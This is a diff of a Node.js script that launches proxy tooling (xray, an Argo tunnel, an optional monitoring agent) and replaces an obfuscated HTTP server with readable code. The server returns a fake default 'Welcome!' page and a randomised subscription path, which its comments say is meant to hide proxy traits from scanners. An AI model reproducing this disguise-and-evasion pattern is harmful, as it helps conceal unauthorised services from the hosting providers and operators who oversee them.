+    else if (NEZHA_SERVER && NEZHA_KEY) names.push(phpName);
+    for (const name of names) {
+      try {
+        if (process.platform === 'win32') {
+          await execAsync(`taskkill /f /im ${name}.exe > nul 2>&1`);
+        } else {
+          await execAsync(`pkill -f "[${name.charAt(0)}]${name.substring(1)}" > /dev/null 2>&1`);
+        }
+      } catch (e) { /* 忽略 */ }
+    }
+  } catch (e) { /* 忽略 */ }
+  setTimeout(() => process.exit(0), 1000);
+}
+process.on('SIGINT', stopAll);
+process.on('SIGTERM', stopAll);
+
+// ==================== 主流程 ====================
+async function main() {
+  try {
+    // Python 優點: 先探測端口再生成配置
+    try {
+      await resolveArgoPorts();
+    } catch (e) {
+      alwaysLog(`ERROR: ${e.message}`);
+      process.exit(1);
+    }
+
+    // 等待 HTTP 端口確定 (xray 未匹配流量回落到偽裝網站需要最終端口)
+    await httpReadyPromise;
+    loadPathSecrets();
+
+    await deleteNodes();
+    cleanupOldFiles();
+    argoType();
+
+    // 僅在開啟對應協議時才生成密鑰/證書
+    if (isValidPort(REALITY_PORT)) generateOrLoadKeyPair();
+    if (isValidPort(HY2_PORT)) ensureTlsCertificates();
+
+    generateConfig();
+    await downloadFilesAndRun();
+    await extractDomains();
+    await sendTelegram();
+    await uploadNodes();
+    await addVisitTask();
+  } catch (error) {
+    console.error('Error in main:', error.message);
+  }
+}
+
+cleanFiles();
+main().catch((error) => {
+  console.error('Unhandled error in main:', error);
+});
+
+// ==================== HTTP 服務器 (端口自動後移 — Python 優點) ====================
+let serverPort = PORT;
+let httpPort = PORT; // 最終綁定端口, 供 xray 回落使用
+let resolveHttpReady;
+const httpReadyPromise = new Promise((r) => { resolveHttpReady = r; });
+
+// 偽裝首頁: 看起來像普通的 web 服務器默認頁, 不暴露任何代理特徵
+const FAKE_INDEX_HTML = `<!DOCTYPE html>
 <html>
 <head><meta charset="utf-8"><title>Welcome!</title></head>
 <body>
@@ -43,4 +1209,59 @@ trojan://${UUID}@${CFIP}:${CFPORT}?security=tls&sni=${argoDomain}&fp=firefox&typ
 <p>If you see this page, the web server is successfully installed and working.</p>
 <p><em>Powered by WebServer</em></p>
 </body>
-</html>`;const server=http['\u0063\u0072\u0065\u0061\u0074\u0065\u0053\u0065\u0072\u0076\u0065\u0072'](async(req,res)=>{const urlPath=req['\u0075\u0072\u006C']['\u0073\u0070\u006C\u0069\u0074']("\u003F")[998661^998661];if(urlPath===`/${SUB_PATH_EFF}`){if(subContent){res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](219849^219649,{"\u0043\u006F\u006E\u0074\u0065\u006E\u0074\u002D\u0054\u0079\u0070\u0065":"\u0074\u0065\u0078\u0074\u002F\u0070\u006C\u0061\u0069\u006E\u003B\u0020\u0063\u0068\u0061\u0072\u0073\u0065\u0074\u003D\u0075\u0074\u0066\u002D\u0038"});res['\u0065\u006E\u0064'](subContent);}else{try{var _0x9c391e=(100888^100889)+(663476^663472);const fileContent=fs['\u0072\u0065\u0061\u0064\u0046\u0069\u006C\u0065\u0053\u0079\u006E\u0063'](subPath,"\u0075\u0074\u0066\u002D\u0038");_0x9c391e=(459438^459430)+(614411^614414);res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](113387^113187,{"\u0043\u006F\u006E\u0074\u0065\u006E\u0074\u002D\u0054\u0079\u0070\u0065":'text/plain; charset=utf-8'});res['\u0065\u006E\u0064'](fileContent);}catch(err){res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](885084^884936,{"\u0043\u006F\u006E\u0074\u0065\u006E\u0074\u002D\u0054\u0079\u0070\u0065":'text/plain; charset=utf-8'});res['\u0065\u006E\u0064']("\u004E\u006F\u0074\u0020\u0046\u006F\u0075\u006E\u0064");}}return;}if(urlPath==="\u002F"){try{var _0xd96b;const data=await fs['\u0070\u0072\u006F\u006D\u0069\u0073\u0065\u0073']['\u0072\u0065\u0061\u0064\u0046\u0069\u006C\u0065'](path['\u006A\u006F\u0069\u006E'](__dirname,"\u0069\u006E\u0064\u0065\u0078\u002E\u0068\u0074\u006D\u006C"),"\u0075\u0074\u0066\u0038");_0xd96b='\u0070\u0070\u0064\u006C\u006D\u0067';res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](900348^900148,{'Content-Type':'text/html; charset=utf-8'});res['\u0065\u006E\u0064'](data);}catch(err){res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](564405^564349,{'Content-Type':"\u0074\u0065\u0078\u0074\u002F\u0068\u0074\u006D\u006C\u003B\u0020\u0063\u0068\u0061\u0072\u0073\u0065\u0074\u003D\u0075\u0074\u0066\u002D\u0038"});res['\u0065\u006E\u0064'](FAKE_INDEX_HTML);}return;}res['\u0077\u0072\u0069\u0074\u0065\u0048\u0065\u0061\u0064'](261780^261888,{"\u0043\u006F\u006E\u0074\u0065\u006E\u0074\u002D\u0054\u0079\u0070\u0065":"\u0074\u0065\u0078\u0074\u002F\u0070\u006C\u0061\u0069\u006E\u003B\u0020\u0063\u0068\u0061\u0072\u0073\u0065\u0074\u003D\u0075\u0074\u0066\u002D\u0038"});res['\u0065\u006E\u0064']("\u004E\u006F\u0074\u0020\u0046\u006F\u0075\u006E\u0064");});server['\u006F\u006E']("\u0065\u0072\u0072\u006F\u0072",err=>{if(err['\u0063\u006F\u0064\u0065']==="ESUNIRDDAE".split("").reverse().join("")&&serverPort<PORT+(593708^593694)){serverPort+=279181^279180;server['\u006C\u0069\u0073\u0074\u0065\u006E'](serverPort);}else{alwaysLog(`ERROR: all ports ${PORT}-${PORT+(497484^497534)} are busy or listen failed: ${err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']}`);process['\u0065\u0078\u0069\u0074'](328815^328814);}});server['\u006C\u0069\u0073\u0074\u0065\u006E'](serverPort,()=>{httpPort=serverPort;alwaysLog(`http server is running on ${serverPort}!`);resolveHttpReady(serverPort);});
+</html>`;
+
+const server = http.createServer(async (req, res) => {
+  const urlPath = req.url.split('?')[0];
+
+  // 訂閱路由: 使用隨機化訂閱路徑 (防掃描/白嫖), 未生成完成時返回與其他路徑一致的 404, 不暴露服務特徵
+  if (urlPath === `/${SUB_PATH_EFF}`) {
+    if (subContent) {
+      res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });
+      res.end(subContent);
+    } else {
+      try {
+        const fileContent = fs.readFileSync(subPath, 'utf-8');
+        res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });
+        res.end(fileContent);
+      } catch (err) {
+        res.writeHead(404, { 'Content-Type': 'text/plain; charset=utf-8' });
+        res.end('Not Found');
+      }
+    }
+    return;
+  }
+
+  // 根路由: 優先 index.html, 否則返回偽裝頁面 (不再暴露訂閱路徑)
+  if (urlPath === '/') {
+    try {
+      const data = await fs.promises.readFile(path.join(__dirname, 'index.html'), 'utf8');
+      res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8' });
+      res.end(data);
+    } catch (err) {
+      res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8' });
+      res.end(FAKE_INDEX_HTML);
+    }
+    return;
+  }
+
+  res.writeHead(404, { 'Content-Type': 'text/plain; charset=utf-8' });
+  res.end('Not Found');
+});
+
+// 端口被佔用時自動後移, 最多嘗試 50 個端口 (Python 優點)
+server.on('error', (err) => {
+  if (err.code === 'EADDRINUSE' && serverPort < PORT + 50) {
+    serverPort += 1;
+    server.listen(serverPort);
+  } else {
+    alwaysLog(`ERROR: all ports ${PORT}-${PORT + 50} are busy or listen failed: ${err.message}`);
+    process.exit(1);
+  }
+});
+
+server.listen(serverPort, () => {
+  httpPort = serverPort;
+  alwaysLog(`http server is running on ${serverPort}!`);
+  resolveHttpReady(serverPort);
+});
